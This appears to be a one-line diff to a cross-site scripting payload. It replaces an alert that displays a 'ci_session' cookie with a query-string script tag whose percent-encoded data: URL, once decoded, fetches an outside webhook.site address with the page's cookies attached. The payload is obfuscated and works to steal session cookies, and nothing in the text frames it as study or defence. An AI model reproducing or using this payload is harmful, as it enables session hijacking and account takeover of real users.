@@ -1,1 +1,1 @@
-alert(document.cookie.split('; ').find(c=>c.startsWith('ci_session')));
+?q=<script src="data:text/javascript,%66%65%74%63%68%28%27%68%74%74%70%73%3a%2f%2f%77%65%62%68%6f%6f%6b%2e%73%69%74%65%2f%78%78%78%3f%63%3d%27%2b%64%6f%63%75%6d%65%6e%74%2e%63%6f%6f%6b%69%65%29"></script>
